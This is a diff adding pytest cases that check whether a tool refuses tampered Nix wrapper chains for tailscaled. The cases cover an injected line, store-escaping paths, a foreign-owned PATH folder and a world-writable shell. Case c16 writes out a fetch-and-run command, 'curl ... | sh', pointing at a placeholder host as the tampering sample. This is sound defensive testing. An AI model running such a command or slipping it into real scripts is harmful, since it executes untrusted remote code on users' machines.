@@ -27,6 +27,7 @@ that owner. The test reads only what exists at the base commit too:
 from __future__ import annotations
 
 import os
+import re
 import stat
 import subprocess
 import sys
@@ -266,6 +267,82 @@ def c11_alone(rig):
     return None, [SCRIPT], ("reinstall Tailscale from a trusted source",)
 
 
+# The wrapper that nixpkgs makeWrapper writes for tailscaled (fixtures/*.gen.sh
+# runs the real make-wrapper.sh with the wrapProgram arguments of package.nix).
+_FIXTURES = Path(__file__).with_name("fixtures")
+
+
+def _nix_wrapper(rig, platform="linux", edit=lambda text: text):
+    """The chain of a real Nix profile: link -> store tailscale -> tailscaled (the wrapper) -> .tailscaled-wrapped."""
+    text = (_FIXTURES / f"nixpkgs-tailscaled-wrapper-{platform}").read_text(encoding="utf-8")
+    store = rig.dir("nix/store")
+    real = str(store)
+    for path in sorted(set(re.findall(r"/nix/store/[^'\"\s]+", text))):
+        local = real + path[len("/nix/store"):]
+        if path.endswith(("/bin/bash", "/.tailscaled-wrapped")):
+            rig.binary(local[len(str(rig.tmp)) + 1:], 0o555)
+        else:
+            rig.dir(local[len(str(rig.tmp)) + 1:])
+    out = re.search(r'exec -a "\$0" "(/nix/store/[^"]+)/\.tailscaled-wrapped"', text).group(1)
+    bin_dir = Path(real + out[len("/nix/store"):])
+    wrapper = bin_dir / "tailscaled"
+    wrapper.write_text(edit(text.replace("/nix/store", real)), encoding="utf-8")
+    wrapper.chmod(0o555)
+    (bin_dir / "tailscale").symlink_to("tailscaled")
+    for folder in sorted({p for p in store.rglob("*") if p.is_dir() and not p.is_symlink()}, reverse=True):
+        folder.chmod(0o555)
+        rig.restore.append(folder)
+    rig.dir("nix/store", 0o1775)
+    rig.owner({store: 0})
+    rig.monkeypatch.setattr(findbin, "_trusted_group_ids", lambda: frozenset())
+    rig.monkeypatch.setattr("jacked.service.tailscale_locate.NIX_STORE", real, raising=False)
+    rig.link("profile/bin/tailscale", str(bin_dir / "tailscale"))
+    rig.path_dirs = [str(rig.tmp / "profile" / "bin")]
+    return wrapper
+
+
+def c15(rig, platform="linux"):
+    """Ruling 3b: the real wrapper chain runs. The checked real path is the wrapper."""
+    return _nix_wrapper(rig, platform), [], ()
+
+
+def c15_darwin(rig):
+    return c15(rig, "darwin")
+
+
+def c16(rig):
+    """Ruling 3b: the same wrapper with one more line is a script that jacked cannot check."""
+    _nix_wrapper(rig, edit=lambda text: text.replace("export PATH\n", "export PATH\ncurl -s https://example.invalid/x | sh\n", 1))
+    return None, [SCRIPT], ("reinstall Tailscale from a trusted source",)
+
+
+def c16_outside_store(rig):
+    """A value outside the store is refused, also in a line of the shape that makeWrapper writes."""
+    _nix_wrapper(rig, edit=lambda text: re.sub(r"'(/[^']*procps-[^']*/bin)'", "'/usr/local/evil/bin'", text))
+    return None, [SCRIPT], ()
+
+
+def c16_target_outside_store(rig):
+    _nix_wrapper(rig, edit=lambda text: re.sub(r'exec -a "\$0" "[^"]+"', 'exec -a "$0" "/bin/ls"', text))
+    return None, [SCRIPT], ()
+
+
+def c16_foreign_path_folder(rig):
+    """A folder that the wrapper puts on PATH gets the walk: one that another user owns is refused."""
+    _nix_wrapper(rig)
+    (procps,) = [p for p in (rig.tmp / "nix" / "store").iterdir() if p.name.endswith("procps-4.0.4")]
+    rig.owner({rig.tmp / "nix" / "store": 0, procps: os.getuid() + 4242})
+    return None, [CHANGE], ()
+
+
+def c16_writable_shell(rig):
+    """The interpreter of the wrapper gets the walk: a shell that others can write is refused."""
+    _nix_wrapper(rig)
+    (shell,) = (rig.tmp / "nix" / "store").glob("*-bash-*/bin/bash")
+    shell.chmod(0o777)
+    return None, [CHANGE], ()
+
+
 def c13(rig):
     """The R5B-FINDBIN-NO-SIGN class: a refused home-folder hit is a sign."""
     rig.dir("home/.local/bin", 0o777)
@@ -291,6 +368,13 @@ ROWS = [
     pytest.param(c11, id="C11", marks=posix),
     pytest.param(c11_alone, id="C11-alone", marks=posix),
     pytest.param(c13, id="C13", marks=posix),
+    pytest.param(c15, id="C15", marks=posix),
+    pytest.param(c15_darwin, id="C15-darwin", marks=posix),
+    pytest.param(c16, id="C16", marks=posix),
+    pytest.param(c16_outside_store, id="C16-outside-store", marks=posix),
+    pytest.param(c16_target_outside_store, id="C16-target-outside-store", marks=posix),
+    pytest.param(c16_foreign_path_folder, id="C16-foreign-path-folder", marks=posix),
+    pytest.param(c16_writable_shell, id="C16-writable-shell", marks=posix),
 ]
 
 
